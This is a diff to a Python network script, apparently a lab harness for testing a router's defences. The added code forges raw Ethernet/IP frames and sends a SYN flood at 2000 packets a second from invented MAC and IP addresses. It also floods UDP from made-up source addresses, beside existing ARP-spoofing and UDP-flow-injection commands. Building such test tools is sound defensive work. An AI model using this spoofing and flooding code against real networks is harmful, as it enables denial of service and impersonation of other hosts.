@@ -5,6 +5,8 @@ arp ADDR               says five times to everybody that ADDR is at this card
 port67 ADDR            a datagram to an internet server on the DHCP port
 steal ADDR PORT DEST   sends into another device's running UDP flow, from its address and port
 hold PORT DEST         that flow: a stream of small datagrams from DEST
+syns SECONDS ROUTER    asks for web pages with 2000 packets a second, from 40 cards that nobody has
+invent FIRST COUNT ROUTER   the devices of crowd.uc each send from 60 addresses they have made up; ROUTER: its card
 other                  a name server on 1053 (every name is 198.18.0.5) and a transparent TCP server on 1602
 """
 import select
@@ -73,6 +75,41 @@ def hold(port, dest):
     s = datagrams(3, '0.0.0.0', int(port))
     s.sendto(b'stream', (dest, 5000))
     print(count(s, 60), 'of the stream')
+
+
+def frame(router, card, address, protocol, body):
+    def add(data):
+        total = sum(struct.unpack('!%dH' % (len(data) // 2), data))
+        while total >> 16:
+            total = (total & 65535) + (total >> 16)
+        return struct.pack('!H', ~total & 65535)
+    head = struct.pack('!BBHHHBBH4s4s', 0x45, 0, 20 + len(body), 0, 0, 64, protocol, 0, bytes(address), socket.inet_aton('203.0.113.10'))
+    return router + bytes(card) + b'\x08\x00' + head[:10] + add(head) + head[12:] + body
+
+
+def wire():
+    s = socket.socket(socket.AF_PACKET, socket.SOCK_RAW)
+    s.bind(('wl0', 0x800))
+    return s
+
+
+def syns(seconds, router):
+    s, router, n, start = wire(), bytes.fromhex(router.replace(':', '')), 0, time.time()
+    while (passed := time.time() - start) < float(seconds):
+        while n < passed * 2000:
+            card = n % 40
+            tcp = struct.pack('!HHIIBBHHH', 1024 + n // 40 % 60000, 80, n, 0, 0x50, 2, 1000, 0, 0)
+            s.send(frame(router, [0x4e, 0, 0, 9, 0, card], [192, 168, 77, 100 + card], 6, tcp))
+            n += 1
+        time.sleep(0.005)
+    print(n, 'sent')
+
+
+def invent(first, count, router):
+    s, router = wire(), bytes.fromhex(router.replace(':', ''))
+    for i in range(int(first), int(first) + int(count)):
+        for k in range(60):
+            s.send(frame(router, [0x4e, 0, 0, 1, i >> 8, i & 255], [10, 77, i & 255, k + 1], 17, struct.pack('!HHHH', 5000, 5000, 9, 0) + b'x'))
 
 
 def other():
